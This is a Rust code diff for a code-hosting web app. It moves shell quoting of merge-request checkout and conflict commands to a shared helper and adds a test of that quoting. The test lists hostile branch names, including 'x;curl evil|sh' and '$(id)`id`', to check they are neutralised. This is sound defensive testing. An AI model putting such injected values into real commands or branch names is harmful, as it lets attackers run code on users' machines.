@@ -10,6 +10,7 @@ use axum::response::{IntoResponse, Redirect, Response};
 use axum::{Form, Router};
 use serde::Deserialize;
 use slath_core::authz::{Action, Subject};
+use slath_core::work_scope::shell_quote;
 use slath_db::merge_requests::MergeRequest;
 use slath_markup::refs::RefContext;
 use slath_service::issues::TimelineItem;
@@ -2110,36 +2111,38 @@ async fn heading(
     let mr_branch = format!("mr/{n}");
     let git_checkout = if sees {
         format!(
-            "git fetch {u} {b}:{b} && git switch {b}",
-            u = sh(&auth_url),
-            b = sh(&mr_branch)
+            "git fetch {u} {b}:{b} && \\\ngit switch {b}",
+            u = shell_quote(&auth_url),
+            b = shell_quote(&mr_branch)
         )
     } else {
-        format!("git fetch origin refs/merge-requests/{n}/head && git switch --detach FETCH_HEAD")
+        format!(
+            "git fetch origin refs/merge-requests/{n}/head && \\\ngit switch --detach FETCH_HEAD"
+        )
     };
     // jj fetches branches only: a fork's branch comes from the fork unless
     // mr/<n> shows here.
     let jj_checkout = match &source_repo {
         Some(_) if sees => format!(
-            "jj git remote set-url origin {u} && jj git fetch --branch {b} && jj bookmark track {t} && jj new {b}",
-            u = sh(&auth_url),
-            b = sh(&mr_branch),
-            t = sh(&format!("{mr_branch}@origin"))
+            "jj git remote set-url origin {u} && \\\njj git fetch --branch {b} && \\\njj bookmark track {t} && \\\njj new {b}",
+            u = shell_quote(&auth_url),
+            b = shell_quote(&mr_branch),
+            t = shell_quote(&format!("{mr_branch}@origin"))
         ),
         Some(r) => {
             let remote = r.split('/').next().unwrap_or("fork").to_owned();
             format!(
-                "jj git remote add {rm} {url} && jj git fetch --remote {rm} --branch {b} && jj new {at}",
-                rm = sh(&remote),
-                url = sh(&state.config.server.public_url.join(&format!("/{r}.git"))),
-                b = sh(&branch),
-                at = sh(&format!("{branch}@{remote}"))
+                "jj git remote add {rm} {url} && \\\njj git fetch --remote {rm} --branch {b} && \\\njj new {at}",
+                rm = shell_quote(&remote),
+                url = shell_quote(&state.config.server.public_url.join(&format!("/{r}.git"))),
+                b = shell_quote(&branch),
+                at = shell_quote(&format!("{branch}@{remote}"))
             )
         }
         None => format!(
-            "jj git fetch --remote origin --branch {b} && jj new {r}",
-            b = sh(&branch),
-            r = sh(&format!("{branch}@origin"))
+            "jj git fetch --remote origin --branch {b} && \\\njj new {r}",
+            b = shell_quote(&branch),
+            r = shell_quote(&format!("{branch}@origin"))
         ),
     };
     // The tabs count what the current revision has.
@@ -2334,19 +2337,6 @@ impl MrPage {
             self.header.name,
             enc(name)
         )
-    }
-}
-
-/// Quotes a branch name for a POSIX shell if it needs it.
-fn sh(word: &str) -> String {
-    if !word.is_empty()
-        && word
-            .bytes()
-            .all(|b| b.is_ascii_alphanumeric() || b"-_./@".contains(&b))
-    {
-        word.to_owned()
-    } else {
-        format!("'{}'", word.replace('\'', r"'\''"))
     }
 }
 
@@ -2800,7 +2790,10 @@ async fn mr_page_showing(
         .iter()
         .any(|r| r.key == "conflicts" && r.state != "met");
     let conflict_commands = conflicted.then(|| {
-        slath_service::merge::conflict_commands(&sh(&m.source_branch()), &sh(&m.target_branch))
+        slath_service::merge::conflict_commands(
+            &shell_quote(&m.source_branch()),
+            &shell_quote(&m.target_branch),
+        )
     });
     // A linked merge request merges with its group, in the group's box.
     let group = state
@@ -3982,8 +3975,8 @@ async fn conflict_view(
             None => (id.to_owned(), shown.commit_oid.clone()),
         };
         slath_service::merge::jj_conflict_commands(
-            &sh(&m.source_branch()),
-            &sh(&m.target_branch),
+            &shell_quote(&m.source_branch()),
+            &shell_quote(&m.target_branch),
             &change,
             &commit.chars().take(12).collect::<String>(),
         )
@@ -5497,7 +5490,36 @@ pub fn router() -> Router<AppState> {
 
 #[cfg(test)]
 mod tests {
-    use super::{Card, UNVIEWED_SHOWN};
+    use super::{Card, UNVIEWED_SHOWN, shell_quote};
+
+    /// Commands to copy highlight as shell code without an error token,
+    /// also for branch names full of shell metacharacters, and their
+    /// placeholders stay in comments.
+    #[test]
+    fn copied_commands_are_clean_shell() {
+        for name in [
+            "topic",
+            "fix/a b",
+            "x;curl evil|sh",
+            "$(id)`id`",
+            "it's\"q\"&&",
+        ] {
+            let (source, target) = (shell_quote(name), shell_quote("main"));
+            let (git, jj) = slath_service::merge::conflict_commands(&source, &target);
+            let (git2, jj2) =
+                slath_service::merge::jj_conflict_commands(&source, &target, "kxwmqrst", "a1b2c3d");
+            for code in [git, jj, git2, jj2] {
+                let html = slath_markup::shell(&code);
+                assert!(!html.contains("hl-err"), "{name}: {html}");
+                for line in code.lines().filter(|l| l.contains('<')) {
+                    assert!(
+                        line.starts_with('#'),
+                        "placeholder outside a comment: {line}"
+                    );
+                }
+            }
+        }
+    }
 
     fn card(files: usize, all: bool) -> Card {
         Card {
